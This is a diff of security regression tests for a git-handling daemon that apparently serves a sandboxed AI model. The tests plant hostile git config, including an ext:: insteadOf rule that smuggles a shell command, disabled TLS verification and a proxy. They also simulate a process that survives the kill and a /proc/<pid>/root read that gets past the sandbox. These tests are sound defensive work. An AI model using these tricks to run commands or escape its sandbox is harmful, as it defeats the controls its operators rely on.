+test("8GO 2: read 1, a planted http.<full repo url> sslVerify=false and proxy never take effect", async () => {
+	await hostileRun("read1-transport", { survivor: "during" });
+});
+
+test("8GO 3: read 2, protocol.ext.allow plus insteadOf ext:: never runs, on clone, bare clone, ls-remote or push", async () => {
+	await hostileRun("read2-ext", { survivor: "during" });
+});
+
+test("8GO 4: read 2 with the config protocol pins removed: GIT_ALLOW_PROTOCOL alone blocks it", async () => {
+	const url = `${cfg.forgeUrl}/8gi-foundation/demo.git`;
+	const marker = path.join(root, "MARKER4");
+	const planted = plantedGitDir([
+		["protocol.ext.allow", "always"],
+		[`url.ext::sh -c touch% ${marker}.insteadOf`, url],
+	]);
+	const place = openGitPlace(cfg, url);
+	const full = gitEnv(cfg, place, { forge: url });
+	// The same env with every protocol.* pin taken out of GIT_CONFIG_*.
+	const pairs: Array<[string, string]> = [];
+	for (let i = 0; i < Number(full.GIT_CONFIG_COUNT); i++) {
+		const k = full[`GIT_CONFIG_KEY_${i}`] as string;
+		if (!k.startsWith("protocol.")) pairs.push([k, full[`GIT_CONFIG_VALUE_${i}`] as string]);
+		delete full[`GIT_CONFIG_KEY_${i}`];
+		delete full[`GIT_CONFIG_VALUE_${i}`];
+	}
+	full.GIT_CONFIG_COUNT = String(pairs.length);
+	pairs.forEach(([k, v], i) => {
+		full[`GIT_CONFIG_KEY_${i}`] = k;
+		full[`GIT_CONFIG_VALUE_${i}`] = v;
+	});
+	expect(full.GIT_ALLOW_PROTOCOL).toBe("https");
+	const r = await gitAsync(["--git-dir", planted, "ls-remote", url], full as NodeJS.ProcessEnv);
+	expect(r.code).not.toBe(0);
+	expect(r.err).toContain("not allowed");
+	expect(fs.existsSync(marker)).toBe(false);
+	// Control: without GIT_ALLOW_PROTOCOL too, the planted repro runs. The test is live.
+	const bare = { ...full } as Record<string, string | undefined>;
+	delete bare.GIT_ALLOW_PROTOCOL;
+	await gitAsync(["--git-dir", planted, "ls-remote", url], bare as NodeJS.ProcessEnv);
+	expect(fs.existsSync(marker)).toBe(true);
+	fs.rmSync(place.dir, { recursive: true, force: true });
+});
+
+test("8GO 5: unpinned keys (include.path, http.<forge>.sslCAInfo, pushInsteadOf) never take effect; .git as a file", async () => {
+	await hostileRun("unpinned", { survivor: "during", gitfileForm: true });
+});
+
+test("8GO 6: live survivor: a setsid process escapes the kill, plants read 1 and read 2 everywhere it can; the PR still opens clean", async () => {
+	const w = await hostileRun("all", { survivor: "during" });
+	// It escaped the kill: it was still alive when the run finished (stop() ends it).
+	expect(w.survivorPid).toBeGreaterThan(1);
+});
+
+test("8GO 7: pre-turn survivor: one left from an earlier issue is running when the next clone starts", async () => {
+	await hostileRun("all", { survivor: "before" });
+});
+
+test("8GO 8: structure: forge calls use a git dir under the denied root or none; ls-remote none; cwd, HOME and index there too", async () => {
+	const forge = httpForge(root);
+	const bin = path.join(root, "bin-structure");
+	const log = path.join(root, "git-structure.log");
+	fs.mkdirSync(bin);
+	fs.writeFileSync(
+		path.join(bin, "git"),
+		`#!/bin/sh
+forge=no; env | grep -q '^GIT_CONFIG_KEY_[0-9]*=credential\\..*\\.helper$' && forge=yes
+printf '%s\\t%s\\t%s\\t%s\\t%s\\n' "$forge" "$PWD" "$HOME" "$GIT_INDEX_FILE" "$*" >> ${log}
+exec ${REAL_GIT} "$@"
+`,
+		{ mode: 0o755 },
+	);
+	const savedPath = process.env.PATH;
+	process.env.PATH = `${bin}:${savedPath}`;
+	cfg = { ...cfg, forgeUrl: forge.url };
+	try {
+		const d = deps((dir) => fs.appendFileSync(path.join(dir, "README.md"), "x\n"));
+		d.cloneUrl = () => `${forge.url}/remote.git`;
+		expect((await workIssue(issue(4), d)).kind).toBe("pr");
+	} finally {
+		process.env.PATH = savedPath;
+		forge.stop();
+	}
+	const deniedRoot = path.join(root, "data", "keys", "vessel-git");
+	const calls = gitCalls(log);
+	for (const c of calls) {
+		expect(under(c.cwd, deniedRoot)).toBe(true);
+		expect(under(c.home, deniedRoot)).toBe(true);
+		if (c.sub === "ls-remote") expect(c.gitDir).toBeNull();
+		else expect(c.gitDir !== null && under(c.gitDir, deniedRoot)).toBe(true);
+		if (c.index) expect(under(c.index, deniedRoot)).toBe(true);
+	}
+	expect(calls.filter((c) => c.forge).map((c) => c.sub)).toEqual([
+		"clone",
+		"clone",
+		"ls-remote",
+		"push",
+	]);
+	// The tokenless steps read the model's tree as work tree, with git dir and index denied.
+	const add = calls.find((c) => c.sub === "add");
+	expect(add?.args.some((a) => a.startsWith("--work-tree="))).toBe(true);
+	expect(add?.index).not.toBe("");
+	expect(forge.seen).toContain(basic(TOKEN));
+});
+
+test("8GO 9: boot refuses when the git root is not inside a dir the applied sandbox denies", async () => {
+	const dataDir = path.join(root, "data");
+	const env = { EIGHT_VESSEL_WORK: "1", VESSEL_CODE: "8to" };
+	const lines: string[] = [];
+	let started = 0;
+	const boot = (deniedDirs: string[]) =>
+		bootVesselWork({
+			env,
+			dataDir,
+			hasCap: true,
+			sandbox: { applied: true, mechanism: "seatbelt", deniedDirs, pidIsolated: true },
+			uid: 1000,
+			platform: "darwin",
+			log: (l) => lines.push(l),
+			start: () => {
+				started++;
+				return () => {};
+			},
+		});
+	// The profile does not deny <data>/keys/: writable from the sandbox, so no start.
+	expect(await boot([])).toBeNull();
+	expect(await boot([path.join(dataDir, "secrets")])).toBeNull();
+	expect(await boot([path.join(root, "elsewhere", "keys")])).toBeNull();
+	expect(started).toBe(0);
+	expect(lines).toHaveLength(3);
+	expect(lines[0]).toContain("[vessel-work] not started:");
+	expect(lines[0]).toContain("is not inside a dir the run_command sandbox denies");
+	expect(await boot([path.join(dataDir, "keys")])).not.toBeNull();
+	expect(started).toBe(1);
+	// Against the real profile object: <data>/keys/ is denied only when <data> is a protected root.
+	const saved = process.env.EIGHT_DATA_DIR;
+	try {
+		process.env.EIGHT_DATA_DIR = dataDir;
+		const denied = protectedRunCommandPaths().dirs.filter((d) => path.basename(d) === "keys");
+		expect(gitRootRefusal(vesselGitRoot(cfg), denied)).toBeNull();
+		delete process.env.EIGHT_DATA_DIR;
+		const other = protectedRunCommandPaths().dirs.filter((d) => path.basename(d) === "keys");
+		expect(gitRootRefusal(vesselGitRoot(cfg), other)).toContain("is not inside");
+	} finally {
+		if (saved === undefined) delete process.env.EIGHT_DATA_DIR;
+		else process.env.EIGHT_DATA_DIR = saved;
+	}
+});
+
+// ── 8SO on PR 71 at 17469338: Linux /proc bypass and a root daemon ──
+
+test("8SO: vessel work never starts as root, and on Linux never without bwrap's own PID namespace and /proc", async () => {
+	const dataDir = path.join(root, "data");
+	const deniedDirs = [path.join(dataDir, "keys")];
+	const lines: string[] = [];
+	let started = 0;
+	const boot = (sandbox: SandboxStatus, uid: number, platform: NodeJS.Platform) =>
+		bootVesselWork({
+			env: { EIGHT_VESSEL_WORK: "1", VESSEL_CODE: "8to" },
+			dataDir,
+			hasCap: true,
+			sandbox,
+			uid,
+			platform,
+			log: (l) => lines.push(l),
+			start: () => {
+				started++;
+				return () => {};
+			},
+		});
+	const isolated = { applied: true as const, mechanism: "bwrap", deniedDirs, pidIsolated: true };
+	// Root: a sandboxed command could replace /usr/bin/git or /bin/sh.
+	expect(await boot(isolated, 0, "linux")).toBeNull();
+	expect(await boot({ ...isolated, mechanism: "seatbelt" }, 0, "darwin")).toBeNull();
+	expect(lines.at(-1)).toContain("runs as root (uid 0)");
+	// Linux, bwrap without the PID namespace: /proc/<daemon pid>/root reaches keys/.
+	const leaky = {
+		...isolated,
+		pidIsolated: false,
+		isolationReason: "bwrap runs without --unshare-pid --proc /proc",
+	};
+	expect(await boot(leaky, 1000, "linux")).toBeNull();
+	expect(lines.at(-1)).toContain("not in its own PID namespace with a fresh /proc");
+	expect(lines.at(-1)).toContain("--unshare-pid");
+	expect(await boot({ ...isolated, mechanism: "seatbelt" }, 1000, "linux")).toBeNull();
+	expect(started).toBe(0);
+	expect(await boot(isolated, 1000, "linux")).not.toBeNull();
+	expect(await boot({ ...isolated, mechanism: "seatbelt" }, 1000, "darwin")).not.toBeNull();
+	expect(started).toBe(2);
+});
+
+test("8SO: the PID isolation probe wants --unshare-pid --proc /proc and catches a /proc/<pid>/root read", () => {
+	const keys = path.join(root, "data", "keys");
+	const args = buildBwrapArgs({ roots: [], files: [], dirs: [keys] });
+	const run = (argv: string[]) =>
+		(Bun.spawnSync(argv, { stdout: "ignore", stderr: "ignore" }).exitCode ?? 1) as number;
+	const noWrap = (bin: string, a: string[]) => [bin, ...a];
+	// The args: each flag is required.
+	expect(bwrapPidIsolation(["--dev-bind", "/", "/"], [keys], run, noWrap)).toContain(
+		"--unshare-pid",
+	);
+	expect(
+		bwrapPidIsolation(
+			args.filter((a) => a !== "--unshare-pid"),
+			[keys],
+			run,
+			noWrap,
+		),
+	).toContain("--unshare-pid");
+	const seen: string[][] = [];
+	expect(
+		bwrapPidIsolation(
+			args,
+			[keys],
+			(argv) => {
+				seen.push(argv);
+				return 1;
+			},
+			noWrap,
+			4242,
+		),
+	).toBeNull();
+	expect(seen[0]?.join(" ")).toContain(`/proc/4242/root${keys}/.proc-canary-4242`);
+	expect(fs.readdirSync(keys).filter((f) => f.startsWith(".proc-canary"))).toEqual([]);
+	if (process.platform !== "linux") return;
+	// Linux, live: unwrapped, the canary opens through /proc/<pid>/root (8SO's bypass) and
+	// the probe refuses.
+	expect(bwrapPidIsolation(args, [keys], run, noWrap)).toContain("through /proc/");
+	// With a PID namespace and a fresh /proc (util-linux unshare standing in for bwrap,
+	// which no Linux host here has), the same read fails and the probe passes.
+	const unshare = (bin: string, a: string[]) => [
+		"unshare",
+		...(process.getuid?.() === 0 ? [] : ["--user", "--map-root-user"]),
+		"--pid",
+		"--fork",
+		"--mount-proc",
+		bin,
+		...a,
+	];
+	if (run(unshare("true", [])) !== 0) return;
+	expect(bwrapPidIsolation(args, [keys], run, unshare)).toBeNull();
+});
+
+test("8SO: the daemon image (infra/hetzner/Dockerfile) runs as a non-root user", () => {
+	const file = path.join(import.meta.dir, "..", "..", "infra", "hetzner", "Dockerfile");
+	const lines = fs.readFileSync(file, "utf8").split("\n");
+	const lastFrom = lines.findLastIndex((l) => /^FROM\s/i.test(l));
+	const users = lines
+		.slice(lastFrom)
+		.filter((l) => /^USER\s/i.test(l))
+		.map((l) => l.replace(/^USER\s+/i, "").trim());
+	expect(users.length).toBeGreaterThan(0);
+	const user = users.at(-1) as string;
+	expect(["root", "0", "0:0", "root:root"]).not.toContain(user);
+	// The daemon's data dir is that user's, so it can run there at all.
+	expect(lines.some((l) => l.includes(`chown -R ${user}:${user} /var/lib/8gent`))).toBe(true);
 });
